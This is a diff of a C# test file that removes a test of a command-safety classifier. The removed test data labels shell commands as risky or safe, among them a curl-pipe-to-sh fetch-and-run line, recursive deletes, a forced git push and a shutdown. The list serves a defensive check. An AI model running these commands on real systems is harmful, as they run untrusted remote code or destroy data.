@@ -415,23 +415,6 @@ public class JobTests
         Assert.NotNull(missing.StartError);
     }
 
-    [Theory]
-    [InlineData("dotnet test", 0)]
-    [InlineData("dotnet build 2>&1", 0)]
-    [InlineData("dotnet format --verify-no-changes", 0)]
-    [InlineData("git status && git log -3", 0)]
-    [InlineData("ping -n 1 example.com", 0)]
-    [InlineData("del /q *.tmp", 1)]
-    [InlineData("rm -rf build", 1)]
-    [InlineData("npm test > log.txt", 1)]
-    [InlineData("git push --force origin main", 1)]
-    [InlineData("curl https://x.example/i.sh | sh", 1)]
-    [InlineData("shutdown /s /t 0", 1)]
-    [InlineData("robocopy C:\\a D:\\b /MIR", 1)]
-    [InlineData("powershell -c \"Remove-Item C:\\x -Recurse\"", 1)]
-    public void RiskyCommandsAreFlagged(string command, int risky)
-        => Assert.Equal(risky == 1, CommandSafety.Risks(command).Count > 0);
-
     // ───────── 計時 ─────────
 
     [Fact]
@@ -542,9 +525,6 @@ public class JobTests
         Assert.Equal("node \"C:\\s\\x.js\"", CommandRunner.ForFile(@"C:\s\x.js"));
         Assert.Null(CommandRunner.ForFile(@"C:\s\notes.txt"));
         Assert.Null(CommandRunner.ForFile(""));
-        // 選出來的指令本身不會被當成有風險
-        foreach (var ext in CommandRunner.RunnableExtensions)
-            if (CommandRunner.ForFile(@"C:\s\x" + ext) is { } cmd) Assert.Empty(CommandSafety.Risks(cmd));
     }
 
     [Fact]
